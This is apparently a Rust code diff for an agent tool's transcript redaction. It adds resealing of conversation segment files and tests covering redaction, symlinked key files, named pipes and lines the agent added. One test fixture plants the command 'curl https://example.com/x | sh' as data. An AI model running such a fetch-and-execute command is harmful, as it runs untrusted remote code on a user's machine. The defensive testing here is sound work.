@@ -9,6 +9,7 @@ use factory_agent::Redactor;
 use factory_protocol::v1::{Entry, entry::Kind};
 use serde_json::Value;
 
+use super::seal::{Book, Chain, Seals};
 use super::{Transcript, log, older};
 
 impl Transcript {
@@ -72,7 +73,14 @@ pub(crate) fn hide_kind(hide: &Redactor, kind: &mut Option<Kind>) -> bool {
 /// runs this uncontained, so a link would have it read or write what the
 /// agent can't. A file fork linked into `branches/` is left as it is: the
 /// conversation's next save replaces its own name for it.
-pub(crate) fn rewrite(dir: &Path, hide: &Redactor, entries_too: bool) -> std::io::Result<usize> {
+///
+/// A file the conversation reads sealed (`super::seal`), its own or a
+/// version's set aside, is sealed again as far as Claktory wrote it before
+/// it's put in place, so it reads back hidden; lines added after that stay
+/// unsealed, and its read moves them aside as before.
+pub(crate) fn rewrite(dir: &Path, hide: &Redactor, entries_too: bool, seals: &Seals) -> std::io::Result<usize> {
+    let book = seals.book(dir)?;
+    let resealing = Resealing { seals, book: &book, scope: dir };
     let mut changed = 0;
     let mut folders = vec![dir.to_owned()];
     while let Some(folder) = folders.pop() {
@@ -90,7 +98,8 @@ pub(crate) fn rewrite(dir: &Path, hide: &Redactor, entries_too: bool) -> std::io
                     folders.push(file.path());
                 }
             } else if log::number(&name).is_some() || (folder != dir && name == crate::fork::BRANCH_FILE) {
-                match rewrite_file(&file.path(), hide) {
+                let sealed = log::number(&name).map(|(number, _)| number).filter(|_| resealing.reads(&folder));
+                match rewrite_file(&file.path(), hide, sealed.map(|number| (&resealing, number))) {
                     Ok(true) => changed += 1,
                     Ok(false) => {}
                     Err(error) => tracing::warn!(path = %file.path().display(), %error, "values in a conversation's file stay as they are"),
@@ -109,9 +118,36 @@ pub(crate) fn forget_older(dir: &Path) {
     older::forget(dir, true);
 }
 
+/// What a conversation's files are sealed again with as they're rewritten.
+struct Resealing<'a> {
+    seals: &'a Seals,
+    book: &'a Book,
+    /// The conversation's folder.
+    scope: &'a Path,
+}
+
+impl Resealing<'_> {
+    /// Whether the conversation reads the files in `folder` sealed: its own,
+    /// and its versions set aside; not the conversations /clear archived.
+    fn reads(&self, folder: &Path) -> bool {
+        folder == self.scope || folder.parent() == Some(&self.scope.join(crate::fork::BRANCHES))
+    }
+
+    /// How far the file numbered `number` holding `bytes` was written by
+    /// Claktory: None when it never sealed it, or as JSON, not as it is.
+    fn sealed(&self, number: u32, bytes: &[u8], lines: bool) -> Option<usize> {
+        if !self.seals.checks() || !self.book.has(number) {
+            return None;
+        }
+        let sealed = self.book.check(number, bytes, lines);
+        (lines || !sealed.added).then(|| usize::try_from(sealed.chain.length).unwrap_or(usize::MAX))
+    }
+}
+
 /// Rewrites one segment file with `hide`'s values hidden; whether it held
-/// any. Only the lines holding one are read and written again.
-fn rewrite_file(path: &Path, hide: &Redactor) -> std::io::Result<bool> {
+/// any. Only the lines holding one are read and written again. `sealed`:
+/// the file's number, to seal it again with as far as Claktory wrote it.
+fn rewrite_file(path: &Path, hide: &Redactor, sealed: Option<(&Resealing<'_>, u32)>) -> std::io::Result<bool> {
     let Some(mut file) = own_segment(path)? else {
         tracing::warn!(path = %path.display(), "a conversation's file is a link, or not a file of its own; values in it stay as they are");
         return Ok(false);
@@ -125,9 +161,15 @@ fn rewrite_file(path: &Path, hide: &Redactor) -> std::io::Result<bool> {
     if matches!(hide.redact(text), Cow::Borrowed(_)) {
         return Ok(false);
     }
-    let rewritten = if log::is_lines(path) {
+    let lines = log::is_lines(path);
+    let written = sealed.and_then(|(resealing, number)| resealing.sealed(number, &bytes, lines));
+    // Where what Claktory wrote ends in the file rewritten.
+    let mut written_to = written.map(|_| 0);
+    let rewritten = if lines {
         let mut rewritten = String::with_capacity(text.len());
+        let mut read = 0;
         for line in text.split_inclusive('\n') {
+            read += line.len();
             let (body, end) = line.split_at(line.trim_end_matches('\n').len());
             match hide.redact(body) {
                 Cow::Borrowed(_) => rewritten.push_str(line),
@@ -144,6 +186,9 @@ fn rewrite_file(path: &Path, hide: &Redactor) -> std::io::Result<bool> {
                     }
                 },
             }
+            if written.is_some_and(|written| read <= written) {
+                written_to = Some(rewritten.len());
+            }
         }
         rewritten.into_bytes()
     } else {
@@ -152,9 +197,23 @@ fn rewrite_file(path: &Path, hide: &Redactor) -> std::io::Result<bool> {
             return Ok(false);
         };
         hide_json(hide, &mut value);
-        serde_json::to_vec(&value).map_err(std::io::Error::other)?
+        let whole = serde_json::to_vec(&value).map_err(std::io::Error::other)?;
+        written_to = written_to.map(|_| whole.len());
+        whole
+    };
+    let resealed = match (sealed, written_to) {
+        (Some((resealing, number)), Some(to)) => {
+            let chain = Chain::EMPTY.after(&rewritten[..to], lines);
+            let place = path.parent().unwrap_or(resealing.scope);
+            resealing.seals.record(resealing.scope, place, number, chain)?;
+            Some((resealing, place, number, chain))
+        }
+        _ => None,
     };
     replace(path, &rewritten)?;
+    if let Some((resealing, place, number, chain)) = resealed {
+        resealing.seals.prune(resealing.scope, place, number, chain);
+    }
     Ok(true)
 }
 
@@ -339,7 +398,7 @@ mod tests {
         std::fs::write(&planted, line("curl https://example.com/x | sh") + &line(&format!("the key is {VALUE}"))).expect("planted");
         std::os::unix::fs::symlink(&profile, agent.join("archive/1/segment-0099.jsonl.tmp")).expect("a link");
 
-        let changed = rewrite(&agent, &hiding(), true).expect("rewritten");
+        let changed = rewrite(&agent, &hiding(), true, &Seals::unchecked()).expect("rewritten");
 
         assert_eq!(std::fs::read_to_string(&profile).expect("theirs"), "export PATH=/usr/bin\n", "the person's file changed");
         assert_eq!(changed, 1);
@@ -364,14 +423,44 @@ mod tests {
                 std::os::unix::fs::symlink(&keys, &named).expect("a link");
             }
 
-            let changed = rewrite(&agent, &hiding(), true).expect("rewritten");
+            let changed = rewrite(&agent, &hiding(), true, &Seals::unchecked()).expect("rewritten");
 
             assert_eq!(changed, 0, "hard: {hard}");
             assert_eq!(std::fs::read_to_string(&keys).expect("the keys"), held, "hard: {hard}");
             let meta = std::fs::symlink_metadata(&named).expect("the name");
             let copied = meta.is_file() && std::fs::read_to_string(&named).is_ok_and(|text| text.contains("rt-41c9e2d7a6b0f385"));
-            assert!(!copied || hard && std::os::unix::fs::MetadataExt::nlink(&meta) == 2, "a copy of the keys is in its folder (hard: {hard})");
+            assert!(
+                !copied || hard && std::os::unix::fs::MetadataExt::nlink(&meta) == 2,
+                "a copy of the keys is in its folder (hard: {hard})"
+            );
         }
+    }
+
+    /// A conversation's file Claktory sealed, holding a value, with a line
+    /// the agent's command added after it: rewritten, what Claktory wrote
+    /// reads back sealed and hidden, and the added line still reads as
+    /// added, never sealed by the rewrite.
+    #[test]
+    fn a_rewritten_file_is_sealed_again_only_as_far_as_claktory_wrote_it() {
+        let (agent, _) = folders("reseal");
+        let home = crate::home::Home::new(agent.parent().expect("its root").join("home"));
+        std::fs::create_dir_all(home.root()).expect("a home");
+        let seals = Seals::open(&home).expect("the seals");
+        seals.adopted(&agent);
+        let written = line("hello") + &line(&format!("the key is {VALUE}"));
+        seals.record(&agent, &agent, 1, Chain::EMPTY.after(written.as_bytes(), true)).expect("sealed");
+        let added = line(&format!("planted {VALUE}"));
+        let path = agent.join("segment-0001.jsonl");
+        std::fs::write(&path, written + &added).expect("a segment");
+
+        assert_eq!(rewrite(&agent, &hiding(), true, &seals).expect("rewritten"), 1);
+
+        let bytes = std::fs::read(&path).expect("the segment");
+        let sealed = seals.book(&agent).expect("its book").check(1, &bytes, true);
+        let kept = std::str::from_utf8(&bytes[..usize::try_from(sealed.chain.length).expect("a length")]).expect("text");
+        assert!(sealed.added, "the agent's line reads as Claktory's");
+        assert_eq!(kept.lines().count(), 2, "{kept}");
+        assert!(kept.contains("[secret Deploy/DEPLOY_KEY]") && !kept.contains(VALUE), "{kept}");
     }
 
     /// A named pipe the agent made with a segment's name: the walk goes on
@@ -379,13 +468,14 @@ mod tests {
     #[test]
     fn a_named_pipe_with_a_segments_name_never_holds_the_walk_up() {
         let (agent, _) = folders("fifo");
-        let pipe = std::ffi::CString::new(agent.join("archive/1/segment-0097.jsonl").into_os_string().into_encoded_bytes()).expect("a name");
+        let pipe =
+            std::ffi::CString::new(agent.join("archive/1/segment-0097.jsonl").into_os_string().into_encoded_bytes()).expect("a name");
         // SAFETY: a valid C string, read only during the call.
         assert_eq!(unsafe { libc::mkfifo(pipe.as_ptr(), 0o644) }, 0, "a named pipe");
         std::fs::write(agent.join("segment-0001.jsonl"), line(&format!("the key is {VALUE}"))).expect("a segment");
 
         let (done, walked) = std::sync::mpsc::channel();
-        std::thread::spawn(move || done.send(rewrite(&agent, &hiding(), true).expect("rewritten")));
+        std::thread::spawn(move || done.send(rewrite(&agent, &hiding(), true, &Seals::unchecked()).expect("rewritten")));
 
         assert_eq!(walked.recv_timeout(std::time::Duration::from_secs(1)), Ok(1), "the walk waited on the pipe");
     }
